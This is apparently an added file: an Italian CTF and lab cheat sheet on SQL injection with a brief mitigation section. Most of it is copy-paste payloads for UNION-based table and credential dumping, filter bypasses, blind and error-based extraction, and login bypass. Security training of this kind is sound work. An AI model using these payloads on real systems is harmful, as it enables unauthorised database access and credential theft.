@@ -1,0 +1,200 @@
+================================================================================
+SQL INJECTION — GUIDA APPROFONDITA CON ESEMPI E BYPASS FILTRI (CTF / LAB)
+Riferimento: WS_2.1 - SQL Injections
+================================================================================
+Solo target autorizzati.
+================================================================================
+
+--------------------------------------------------------------------------------
+1) RILEVAZIONE RAPIDA
+--------------------------------------------------------------------------------
+
+Probing iniziale (copia-incolla adattando il contesto GET/POST):
+
+  ' 
+  "
+  ')
+  ")
+  '` 
+
+Osserva:
+  - errori SQL (syntax near, unclosed quotation, Unknown column)
+  - differenza di lunghezza/status tra risposta "con apice" e "senza"
+  - tempi di risposta (per blind time-based)
+
+
+--------------------------------------------------------------------------------
+2) CHIUSURA DELLA QUERY E COMMENTI
+--------------------------------------------------------------------------------
+
+MySQL:
+  ' OR '1'='1'-- -
+  ' OR 1=1#
+  (nota: dopo "--" serve spazio o newline in molti client)
+
+PostgreSQL:
+  ' OR 1=1--
+  ' OR 1=1/*
+
+MSSQL:
+  ' OR 1=1--
+
+Commenti inline per spezzare parole chiave filtrate (se il DB li accetta):
+  /**/UN/**/ION/**/SEL/**/ECT
+
+
+--------------------------------------------------------------------------------
+3) ORDER BY PER CONTARE LE COLONNE
+--------------------------------------------------------------------------------
+
+  ' ORDER BY 1-- -
+  ' ORDER BY 2-- -
+  ...
+  Quando compare errore "unknown column" o cambia comportamento, hai il numero
+  massimo di colonne utili al UNION.
+
+
+--------------------------------------------------------------------------------
+4) UNION — ESEMPIO MINIMO (MySQL)
+--------------------------------------------------------------------------------
+
+Supponi 3 colonne (da ORDER BY):
+
+  ' UNION SELECT 1,2,3-- -
+
+Poi sostituisci le colonne "riflessa" nella pagina (spesso una è testo) con:
+
+  @@version
+  user()
+  database()
+
+Tabelle (information_schema):
+
+  ' UNION SELECT 1,table_name,3 FROM information_schema.tables
+    WHERE table_schema=database() LIMIT 0,1-- -
+
+Colonne di una tabella nota "users":
+
+  ' UNION SELECT 1,column_name,3 FROM information_schema.columns
+    WHERE table_schema=database() AND table_name='users' LIMIT 0,1-- -
+
+Lettura dati:
+
+  ' UNION SELECT 1,concat(username,0x3a,password),3 FROM users LIMIT 0,1-- -
+
+
+--------------------------------------------------------------------------------
+5) BYPASS DI FILTRI COMUNI NELLE CHALLENGE
+--------------------------------------------------------------------------------
+
+--- 5.1 Parola "UNION" o "SELECT" bloccata (blacklist) ---
+
+  - Doppia scrittura se il filtro rimuove una sola occorrenza:
+      UNIUNIONON SELSELECTECT
+    Se replace("UNION","") una volta: UNI+ION → UNION
+
+  - Case (dipende da DB/config):
+      UnIoN SeLeCt
+
+  - Commenti interni:
+      UN/**/ION SEL/**/ECT
+
+--- 5.2 Spazi bloccati ---
+
+  Alternativi whitespace:
+    %09  %0a  %0d  %0b  %a0  (dipende dal parser)
+  Parentesi per separare:
+    OR(1=1)
+
+
+--- 5.3 OR / AND bloccati ---
+
+  MySQL: OR può diventare ||
+    ' || 1=1-- -
+
+  Logica equivalente senza OR:
+    ' AND 'a'='a
+    ' AND 0=0
+
+
+--- 5.4 Apici filtrati ---
+
+  - Numerici: se l'injection è in parametro numerico, spesso non servono apici.
+  - Hex string MySQL: 0x61646d696e al posto di 'admin'
+  - CHAR() concatenato
+
+
+--- 5.5 = filtrato ---
+
+  LIKE, REGEXP, BETWEEN:
+    ' OR 1 LIKE 1-- -
+    ' OR 1 BETWEEN 1 AND 1-- -
+
+
+--- 5.6 Blind boolean-based (nessun output di dati) ---
+Esempio concettuale (MySQL):
+
+  ' AND SUBSTRING(database(),1,1)='a'-- -
+  Se la pagina cambia (lunghezza, testo "Welcome", ecc.) puoi iterare a mano
+  o con script (fuori da questa guida).
+
+
+--- 5.7 Blind time-based (MySQL) ---
+
+  ' AND IF(1=1,SLEEP(5),0)-- -
+  ' AND IF(SUBSTRING(user(),1,1)='r',SLEEP(5),0)-- -
+
+
+--- 5.8 LIMIT / OFFSET per enumerare righe ---
+
+  ... LIMIT 1 OFFSET 0-- -
+  ... LIMIT 1 OFFSET 1-- -
+
+
+--------------------------------------------------------------------------------
+6) ERROR-BASED (MySQL — estrazione via errore)
+--------------------------------------------------------------------------------
+
+Funzioni che possono far comparire dati negli errori (se abilitate):
+
+  ' AND extractvalue(1,concat(0x7e,(SELECT @@version),0x7e))-- -
+  ' AND updatexml(1,concat(0x7e,(SELECT user()),0x7e),1)-- -
+
+(La challenge deve mostrarti l'errore nella risposta HTTP.)
+
+
+--------------------------------------------------------------------------------
+7) LOGIN BYPASS (ESEMPIO DIDATTICO)
+--------------------------------------------------------------------------------
+
+Query fragile:
+  SELECT * FROM users WHERE user='$u' AND pass='$p'
+
+Payload su user (password qualsiasi):
+
+  admin'-- -
+  admin'#
+  ' OR 1=1-- -
+
+Attenzione: in CTF spesso serve una forma precisa (spazio, parentesi).
+
+
+--------------------------------------------------------------------------------
+8) STRUMENTI E REGOLAMENTO
+--------------------------------------------------------------------------------
+
+  - Burp Repeater: fondamentale per iterare velocemente.
+  - sqlmap: solo se il regolamento della gara lo consente.
+
+
+--------------------------------------------------------------------------------
+9) MITIGAZIONE
+--------------------------------------------------------------------------------
+
+  Prepared statements / query parametrizzate; least privilege; no print di
+  errori SQL in produzione.
+
+
+================================================================================
+FINE GUIDA
+================================================================================
